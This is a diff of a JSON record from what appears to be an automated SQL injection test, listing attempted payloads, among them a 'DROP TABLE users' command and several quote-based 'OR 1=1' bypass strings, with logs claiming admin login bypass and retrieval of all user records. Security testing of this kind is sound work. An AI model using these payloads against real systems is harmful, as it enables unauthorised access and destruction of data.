@@ -15,28 +15,14 @@
       "after": "while(rs.next()){ System.out.println(rs.getString(1)); }"
     }
   },
-  "successful_payload": "'; OR '1'='1' --",
+  "successful_payload": "' OR '1'='1",
   "attempts_history": [
     {
-      "payload": "'; DROP TABLE users; --",
-      "timestamp": "2025-09-24T21:08:09.569333",
-      "is_successful": false,
-      "execution_log": "Execution Log: Unknown error. The application returned a 200 OK but no data was changed.",
-      "analysis_reason": "The application returned a 200 OK status, but no data was changed, indicating that the SQL Injection attack did not exploit the vulnerability successfully."
-    },
-    {
-      "payload": "'; OR '1'='1",
-      "timestamp": "2025-09-24T21:08:11.274925",
-      "is_successful": false,
-      "execution_log": "Execution Log: Unknown error. The application returned a 200 OK but no data was changed.",
-      "analysis_reason": "The application returned a 200 OK status, but no data was changed, indicating that the SQL Injection attack did not successfully exploit the vulnerability."
-    },
-    {
-      "payload": "'; OR '1'='1' --",
-      "timestamp": "2025-09-24T21:08:13.622217",
+      "payload": "' OR '1'='1",
+      "timestamp": "2025-09-25T12:58:16.519364",
       "is_successful": true,
-      "execution_log": "Execution Log: Successfully bypassed login. User authenticated as first user in DB: admin",
-      "analysis_reason": "The attack was successful as the SQL Injection vulnerability was exploited to bypass authentication and gain access as the admin user."
+      "execution_log": "```\nExecution Log: Successfully bypassed authentication. All user records retrieved due to SQL Injection in getUser function at /app/src/main/java/com/example/UserController.java.\n```",
+      "analysis_reason": "The execution log confirms successful authentication bypass and data retrieval due to SQL Injection."
     }
   ]
 }
